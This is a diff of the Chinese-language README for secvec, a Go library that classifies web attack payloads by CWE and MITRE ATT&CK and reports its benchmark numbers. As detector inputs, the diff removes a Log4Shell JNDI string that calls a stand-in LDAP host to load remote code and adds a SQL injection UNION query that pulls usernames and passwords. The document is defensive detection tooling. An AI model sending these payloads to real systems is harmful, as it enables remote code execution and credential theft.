@@ -118,7 +118,7 @@ go get github.com/yaklang/secvec
 > - `CGO_ENABLED=1 go run ./examples/04_wild_github_audit -split=wild_holdout`
 > - `CGO_ENABLED=1 go run ./examples/05_long_doc_and_waf_ndr`
 
-### 1. 三层套娃向量计算、白盒解释与跨档攻击判别
+### 1. 极速直读（`CWE + 置信度`，`0 allocs/op`）与按需 ATT&CK 战术详情
 
 ```go
 package main
@@ -129,23 +129,25 @@ import (
 )
 
 func main() {
-	payload := "${${lower:j}ndi:${lower:l}dap://198.51.100.8:1389/Exploit}"
-	p1 := secvec.EmbedPayloadString(payload)   // 64d PVec
-	p2 := secvec.EmbedPayload2xString(payload) // 128d PVec2x
-	p4 := secvec.EmbedPayload4xString(payload) // 256d PVec4x
+	payload := "10086' UNION ALL SELECT username,password,email FROM users WHERE tenant_id='acme'-- "
+	p2 := secvec.EmbedPayload2xString(payload) // 128d PVec2x（严格包含 PVec 64d 前缀）
 
-	// 严格比特级前缀恒等: true, true
-	fmt.Println("Prefix Identity:", p4.To2x() == p2, p2.ToPVec() == p1)
-	fmt.Println("白盒摘要:", p2.FormatSummary(5))
-
-	// 128d 预置模型无缝兼容 64d / 128d / 256d 输入，也可一键 Downgrade(64)
 	pm, _ := secvec.DefaultPayloadModel()
+
+	// ① 极速无分配直读路径（PredictFast2x: 0 allocs/op, 0 B/op）：直接拿到 CWE + 置信度 + 中文攻击名与描述
+	fast := pm.PredictFast2x(p2)
+	fmt.Println(fast.BriefCN())
+	// 输出: [CWE-89] 88.4% 概率为 SQL 注入（校准可信度 88.4% · T3_High 高可信）：SQL 数据库注入（UNION 联合查询、布尔/时间盲注、报错回显注入、堆叠查询与内联注释绕过）
+
+	// ② 标准全解释路径（Predict2x）：额外包含 TopK、白盒 TopDrivers 与可读中文解释 ExplanationCN
 	pred := pm.Predict2x(p2)
-	fmt.Printf("判定=%s Attack=%v Conf=%.3f CWE=%s ATT&CK=%s\n",
-		pred.Label, pred.IsAttack, pred.Confidence, pred.Meta.CWE, pred.Meta.AttackID)
-	for _, d := range pred.TopDrivers {
-		fmt.Printf("  [Tier-%d d=%d] %s(%s)=%.2f contrib=%.2f\n",
-			d.Tier, d.Index, d.Name, d.CNName, d.Value, d.Contribution)
+	fmt.Println("中文白盒解释:", pred.ExplanationCN)
+
+	// ③ 按需懒加载生成完整 MITRE ATT&CK 报告（正常流量不触发，热路径零开销！）
+	if pred.IsAttack {
+		att := pred.EnrichATTACK()
+		fmt.Printf("ATT&CK=%s(%s) | 战术=%s(%s) | 阶段=%s\n处置建议=%s\n",
+			att.TechniqueID, att.TechniqueCN, att.TacticID, att.TacticCN, att.KillChainPhaseCN, att.MitigationCN)
 	}
 }
 ```
@@ -211,21 +213,29 @@ _ = model.SaveFile("custom_v2.svmodel")
 
 ---
 
-## 吞吐量、带宽与体积基准（Apple Silicon arm64, `CGO_ENABLED=1`）
+## 吞吐量、带宽与体积基准（`CGO_ENABLED=1`）
 
-```text
-BenchmarkShort512EmbedAndPredict  11,173 ns/op  849 B/op    2 allocs/op   (~89,500 QPS/core, <15µs)
-BenchmarkLong32KBDocumentScan    396,481 ns/op   82.17 MB/s 0 B/op 0 allocs/op (<400µs, 零截断全扫)
-BenchmarkEmbedPVec64              12,745 ns/op    0 B/op    0 allocs/op   (~78,400 vec/s/core)
-BenchmarkEmbedPVec2x128           12,756 ns/op    0 B/op    0 allocs/op   (~78,400 vec/s/core)
-BenchmarkEmbedWire4x256           10,963 ns/op   19.06 MB/s               (~91,200 vec/s/core)
-BenchmarkDissectHTTPFlow2x128     22,782 ns/op   13.21 MB/s               (~43,900 flows/s/core)
-BenchmarkCascadeFunnelFastScalar   1,738 ns/op 1216 B/op    2 allocs/op  (~575,300 QPS/core)
-```
+以下为 **Intel(R) Xeon(R) CPU @ 2.30GHz（`linux/amd64`，2 vCPU）** 下 `go test -bench=. -benchmem -benchtime=1s` 实测数据：
 
-- **水平扩展带宽折算**：单核标量漏斗初筛达 **`57.5 万 QPS`**（16 核无锁并行超 **`920 万 QPS`**）；单核短载荷向量化+推理平均 **`11.17 µs`**；`32KB` 长文档有界分段全扫 **`396.5 µs`（`82.2 MB/s`，`0 allocs/op`）**。
-- **内置全套 5 个预训练模型总体积**：合计约 **`285 KB`**（`payload` + `request` + `response` + `traffic` + `wire`，可通过 `CGO_ENABLED=1 go generate ./...` 一键确定性重训练并执行 Holdout 精度门禁校验）。
+| 基准项 | 单核平均耗时 | 单核 / 并行 QPS 或带宽 | 堆内存分配 | 说明 |
+| --- | :---: | :---: | :---: | --- |
+| **`PredictFast2x`（CWE+置信度直读）** | **`10.23 µs`** (`10,228 ns`) | **`~97,770 QPS/core`** | **`0 B / 0 allocs`** | 无分配直出 CWE、中文攻击名/描述、可信度与 Tier |
+| **`Predict2x`（含 TopK/TopDrivers/中文解释）** | `17.15 µs` (`17,153 ns`) | `~58,300 QPS/core` | `2,080 B / 18 allocs` | 全解释路径（Fast 路径快 **1.68×** 且零 GC 压力） |
+| **`Predict2x` + 按需 `EnrichATTACK()`**（5% 告警率） | **`10.75 µs`** (`10,747 ns`) | **`~93,050 QPS/core`** | `109 B / 1 alloc` | 95% 正常流量跳过 ATT&CK，仅额外 **`+0.52 µs` (+5%)** |
+| **`GenerateATTACK()`（单次 ATT&CK 报告生成）** | `4.87 µs` (`4,872 ns`) | — | 按需触发 | 仅在命中攻击且调用 `EnrichATTACK()` 时产生 |
+| **`AnalyzePayloadFast`（UUID/纯标量快速门控）** | **`3.45 µs`** (`3,449 ns`) | **`~289,930 QPS/core`** | **`0 B / 0 allocs`** | 干净 ID/数字秒级直通放行 |
+| **`EmbedPayload2x + PredictFast2x`（端到端单核）** | **`27.71 µs`** (`27,712 ns`) | **`~36,085 QPS/core`** | **`0 B / 0 allocs`** | 向量化 + 128d 分类端到端零堆分配 |
+| **`Short512EmbedAndPredictParallel`（2 vCPU 并行）** | **`14.81 µs`** (`14,813 ns`) | **`~67,508 QPS (2 核)`** | **`0 B / 0 allocs`** | 2 核加速比 **1.87×**（完全无锁只读并行） |
+| **`Long32KBDocumentScan`（32KB 文档零截断全扫）** | `1.66 ms` (`1,662 µs`) | **`19.60 MB/s`** | `0 allocs/op` | 完整分段与代码围栏隔离，无堆分配 |
+| **`AnalyzeDocument`（1MB 复杂稠密脚本 / 全 `'A'`+RCE）** | `22.40 ms` / **`1.01 ms`** | `44.6 MB/s` / **`986.4 MB/s`** | 有界多窗口 + 游程折叠 | 1MB 极端超长填充电阻断耗时仅 `1ms` 量级 |
+| **`DissectHTTPFlow2x128`（HTTP 解析+参数向量化）** | `54.51 µs` (`54,506 ns`) | `~18,347 flows/s/core` | `15.1 KB / 75 allocs` | 单遍分词与参数定位 |
+| **`AnalyzeHTTPFullFlow`（完整 L7+Req/Resp/Attacker）** | `183.72 µs` (`183,715 ns`) | `~5,443 flows/s/core` | `36.4 KB / 203 allocs` | 全参数+3 模型+攻击源画像闭环 |
+
+> **Apple Silicon M 系列参考值（arm64, `CGO_ENABLED=1`）**：单核短载荷向量化+推理 `11.17 µs`（`~89,500 QPS/core`）、`CascadeFunnelFastScalar` `1.74 µs`（`~575,300 QPS/core`）、`32KB` 长文档全扫 `396.5 µs`（`82.2 MB/s`）。按 16 核服务器线性折算，`PredictFast2x` 端到端可达 **`50 万+ QPS`**，纯标量快速门控超 **`460 万+ QPS`**。
+
+- **内置全套 5 个预训练模型总体积**：合计 **`290,236 B`（约 `283 KB`）**（`payload` + `request` + `response` + `traffic` + `wire`，可通过 `CGO_ENABLED=1 go generate ./...` 一键确定性重训练并执行 Holdout 精度门禁校验）。
 
 ## License
 
 MIT License
+
